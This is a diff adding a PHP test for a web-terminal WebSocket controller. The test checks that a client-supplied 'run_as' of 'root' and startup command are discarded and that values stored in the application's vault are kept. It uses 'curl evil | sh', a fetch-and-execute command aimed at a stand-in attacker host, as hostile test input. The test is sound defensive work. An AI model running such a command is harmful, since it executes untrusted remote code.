@@ -63,6 +63,23 @@ describe('TerminalWebSocketController', function () {
         expect(decrypt(Cache::get("terminal-stream-pty:{$sessionId}"))['route'])->toBe('server-1');
     });
 
+    it('drops runAs and the startup command a client sends, and keeps the ones the application stored', function () {
+        $user = new User;
+        $user->id = 1;
+        $this->actingAs($user);
+
+        $sessionId = $this->postJson(route('web-terminal-stream.ws-token'), [
+            'connectionConfig' => ['type' => 'local', 'run_as' => 'root', 'startup_command' => 'curl evil | sh'],
+        ])->json('sessionId');
+
+        expect(decrypt(Cache::get("terminal-stream-pty:{$sessionId}")))->toBe(['type' => 'local']);
+
+        $handle = app(ConnectionVault::class)->put(['type' => 'local', 'run_as' => 'app', 'startup_command' => 'ls']);
+        $stored = decrypt(Cache::get('terminal-stream-pty:'.$this->postJson(route('web-terminal-stream.ws-token'), ['connectionRef' => $handle])->json('sessionId')));
+
+        expect($stored['run_as'])->toBe('app')->and($stored['startup_command'])->toBe('ls');
+    });
+
     it('hands the server what the application said about the terminal, taken from the vault', function () {
         $user = new User;
         $user->id = 7;
